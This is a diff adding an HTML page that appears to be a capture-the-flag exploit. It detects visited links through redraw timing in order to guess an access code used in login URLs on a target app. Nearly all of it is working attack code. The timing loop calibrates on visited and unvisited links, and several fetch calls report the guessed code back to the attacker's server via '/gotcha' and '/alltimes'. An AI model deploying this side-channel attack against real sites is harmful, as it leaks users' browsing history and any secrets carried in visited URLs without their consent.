@@ -1,0 +1,330 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <style>
+      #out a {
+        color: blue;
+      }
+      #out a:visited {
+        color: purple;
+      }
+    </style>
+    <style>
+      #out {
+        font-size: 5px;
+        overflow: hidden;
+        padding: 20px;
+        width: 35%;
+      }
+      #stats {
+        position: absolute;
+        right: 0;
+        top: 60px;
+        left: 40%;
+      }
+      p {
+        margin: 4px 0;
+      }
+      .linklist span.visited {
+        visibility: hidden;
+        color: white;
+        background: green;
+        border-radius: 5px;
+        padding: 2px;
+        font-size: 8pt;
+      }
+      .linklist span.visited.yes {
+        visibility: visible;
+      }
+      .linklist .timings {
+        font-family: monospace;
+        font-size: 8pt;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>Detecting Visited Links via Redraw Timing</h1>
+    <div xonkeyup="updateParams()">
+      <p>
+        text-shadow:
+        <input id="text-shadow" value="black 1px 1px 50px" size="50" />
+      </p>
+      <p>
+        opacity: <input id="opacity" size="2" value="1" /> font-size:
+        <input id="font-size" size="2" value="3" />px
+      </p>
+      <p>
+        Links: <input id="textlines" value="500" size="2" /> Link Length:
+        <input id="textlen" value="13" size="2" />
+      </p>
+    </div>
+    <div id="out"></div>
+
+    <div id="stats">
+      <p>Current URL: <span id="currentURL"></span></p>
+      <p id="nums"></p>
+      <button onclick="updateParams()">Start</button
+      ><button onclick="stop=true">Stop</button>
+      <div id="log"></div>
+    </div>
+    <script>
+      const username = "rxgty"; // Replace with actual username if needed
+      var urlParamAccessCode = new URLSearchParams(window.location.search);
+      var accessCode = urlParamAccessCode.get("access_code");
+      if (!accessCode) {
+        console.log("[-] access_code param missing from URL");
+        alert("[-] access_code param missing from URL");
+      }
+      var urls = [
+        `http://web-existential-app:1336/api/login?username=${username}&password=` +
+          accessCode, // supposed visited
+        `http://web-existential-app:1336/api/login?username=${username}&password=[]`, // supposed visited
+        // "http://localhost:5578/hidden-access?access_code=[", // never visited
+      ];
+
+      requestAnimationFrame =
+        window.requestAnimationFrame ||
+        window.mozRequestAnimationFrame ||
+        window.webkitRequestAnimationFrame ||
+        window.msRequestAnimationFrame;
+
+      var out = document.getElementById("out");
+      var currentURLout = document.getElementById("currentURL");
+
+      var linkspans = [];
+      var timespans = [];
+      var counter = 0;
+      var posTimes = [];
+      var negTimes = [];
+
+      var stop = true;
+      var start;
+      var currentUrl = 0;
+      var calibIters = 10;
+
+      total = 0;
+      function initStats() {
+        currentUrl = 0;
+        start = NaN;
+        counter = 0;
+        posTimes = [];
+        allTimes = [];
+        negTimes = [];
+        total++;
+        if (stop) {
+          stop = false;
+
+          loop();
+        }
+      }
+
+      function updateParams() {
+        out.style.textShadow = document.getElementById("text-shadow").value;
+        out.style.opacity = parseFloat(
+          document.getElementById("opacity").value
+        );
+        out.style.fontSize = document.getElementById("font-size").value + "px";
+        textLines = parseInt(document.getElementById("textlines").value);
+        textLen = parseInt(document.getElementById("textlen").value);
+        write();
+        resetLinks();
+        initStats();
+      }
+      function write() {
+        var s = "";
+        var url = urls[currentUrl];
+        var text = "";
+        while (text.length < textLen) text += "#";
+
+        for (var i = 0; i < textLines; i++) {
+          s += "<a href=" + url;
+          s += ">" + text;
+          s += "</a> ";
+        }
+        out.innerHTML = s;
+      }
+
+      function updateLinks() {
+        var url = urls[currentUrl];
+        for (var i = 0; i < out.children.length; i++) {
+          out.children[i].href = url;
+          out.children[i].style.color = "red";
+          out.children[i].style.color = "";
+        }
+      }
+
+      function resetLinks() {
+        for (var i = 0; i < out.children.length; i++) {
+          out.children[i].href = "http://" + Math.random() + ".asd";
+          out.children[i].style.color = "red";
+          out.children[i].style.color = "";
+        }
+      }
+
+      function median(list) {
+        list.sort(function (a, b) {
+          return a - b;
+        });
+        if (list.length % 2) {
+          var odd = list.length / 2 - 0.5;
+          return list[odd];
+        } else {
+          var even = list[list.length / 2 - 1];
+          even += list[list.length / 2];
+          even = even / 2;
+          return even;
+        }
+      }
+
+      function loop(timestamp) {
+        if (stop) return;
+
+        console.log(`[*] Starting test ${total}`);
+
+        if (total > 1) {
+          console.log(`[*] Pos times: ${posTimes}`);
+          return;
+        }
+        var diff = (timestamp - start) | 0;
+        start = timestamp;
+
+        if (!isNaN(diff)) {
+          counter++;
+          if (counter % 2 == 0) {
+            resetLinks();
+            if (counter > 4) {
+              if (currentUrl == 0) {
+                // calibrating visited
+                document.getElementById("nums").textContent = "Calibrating...";
+                posTimes.push(diff);
+                allTimes.push(diff);
+                // fetch("/alltimes?arr=" + allTimes.join(","));
+
+                timespans[currentUrl].textContent = posTimes.join(", ");
+
+                // const superhighLatencyFrames = posTimes.filter((x) => x >= 200);
+
+                // if (superhighLatencyFrames.length >= 1) {
+                //   fetch("/gotcha?access_code=" + accessCode);
+                //   stop = true;
+                //   return;
+                // }
+              }
+
+              if (currentUrl == 1) {
+                // calibrating unvisited
+                negTimes.push(diff);
+                posTimes.push(diff);
+                allTimes.push(diff);
+                // fetch("/alltimes?arr=" + allTimes.join(","));
+
+                timespans[currentUrl].textContent = negTimes.join(", ");
+                if (negTimes.length >= calibIters) {
+                  var medianPos = median(posTimes);
+                  var medianNeg = median(negTimes);
+
+                  // if calibration didn't find a big enough difference between pos and neg,
+                  // increase number of links and try again
+                  if (medianPos - medianNeg < 30) {
+                    document.getElementById("textlines").value = textLines + 50;
+                    document.getElementById("textlen").value = textLen + 1;
+                    stop = true;
+                    updateParams();
+                    return;
+                  }
+
+                  threshold = medianNeg + (medianPos - medianNeg) * 0.75;
+                  document.getElementById("nums").textContent =
+                    "Median Visited: " +
+                    medianPos +
+                    "ms  / Median Unvisited: " +
+                    medianNeg +
+                    "ms / Threshold: " +
+                    threshold +
+                    "ms";
+                  timeStart = Date.now();
+                }
+              }
+
+              if (currentUrl >= 2) {
+                timespans[currentUrl].textContent = diff;
+                linkspans[currentUrl].className =
+                  diff >= threshold ? "visited yes" : "visited";
+                incUrl = true;
+              }
+              fetch("/alltimes?char="+ accessCode +"&arr=" + allTimes.join(","));
+              const highLatencyFrames = allTimes.filter((x) => x >= 90);
+              if (highLatencyFrames.length >= 4) {
+                fetch("/gotcha?access_code=" + accessCode);
+                stop = true;
+                return;
+              }
+              const superhighLatencyFrames = allTimes.filter((x) => x >= 200);
+              if (superhighLatencyFrames.length >= 2) {
+                fetch("/gotcha?access_code=" + accessCode);
+                stop = true;
+                return;
+              }
+
+              currentUrl++;
+
+              // keep testing first two links until calibration is completed
+              if (
+                currentUrl == 2 &&
+                (negTimes.length < calibIters || posTimes.length < calibIters)
+              )
+                currentUrl = 0;
+
+              if (currentUrl == urls.length) {
+                timeElapsed = (Date.now() - timeStart) / 1000;
+                document.getElementById("nums").innerHTML +=
+                  "<br>Time elapsed: " +
+                  timeElapsed +
+                  "s, tested " +
+                  (((urls.length - 2) / timeElapsed) | 0) +
+                  " URLs/sec";
+                stop = true;
+              }
+
+              currentURLout.textContent = urls[currentUrl];
+            }
+          } else {
+            updateLinks();
+          }
+        }
+        // check postimes is there any 150+ms more then 3 then location?=gotcha
+        requestAnimationFrame(loop);
+      }
+
+      function setupLinks() {
+        var table = document.createElement("table");
+        table.innerHTML = "<tr><th></th><th>URL</th><th>Times (ms)</th></tr>";
+        table.className = "linklist";
+        for (var i = 0; i < urls.length; i++) {
+          var a = document.createElement("a");
+          a.href = urls[i];
+          a.textContent = urls[i];
+          var times = document.createElement("span");
+          times.className = "timings";
+          var tick = document.createElement("span");
+          tick.textContent = "\u2713";
+          tick.className = "visited";
+          var tr = document.createElement("tr");
+          for (var j = 0; j < 3; j++)
+            tr.appendChild(document.createElement("td"));
+          tr.cells[0].appendChild(tick);
+          tr.cells[1].appendChild(a);
+          tr.cells[2].appendChild(times);
+          table.appendChild(tr);
+
+          timespans[i] = times;
+          linkspans[i] = tick;
+        }
+        document.getElementById("log").appendChild(table);
+      }
+      setupLinks();
+      updateParams();
+      //setTimeout(loop, 2000);
+    </script>
+  </body>
+</html>
